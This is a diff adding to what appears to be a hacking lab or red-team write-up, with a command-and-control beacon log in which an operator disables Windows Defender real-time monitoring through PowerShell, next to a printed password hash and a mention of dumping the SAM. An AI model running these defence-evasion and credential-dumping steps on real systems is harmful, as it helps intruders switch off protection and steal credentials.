@@ -482,6 +482,20 @@ roger:1001:ac54562d17d839edab4495ae6d2e11eb
 
 And now i can just dump the SAM
 
+```python
++--- Task [c0c187cb] closed ----------------------------------------------------------+
+
+[27/12 20:06:42] ethan [287a7c78] beacon > powershell Set-MpPreference -DisableRealtimeMonitoring $true
+[27/12 20:06:42] [*] Task: create new process
+[27/12 20:06:43] [*] Agent called server, sent [132 bytes]
+[27/12 20:06:43] [+] Program C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -c Set-MpPreference -DisableRealtimeMonitoring $true started with PID 784 (output - with output)
+[27/12 20:06:50] [+] Job [287a7c78] finished
+
++--- Task [287a7c78] closed ----------------------------------------------------------+
+```
+
+I can also disable defender if i want!
+
 
 
 
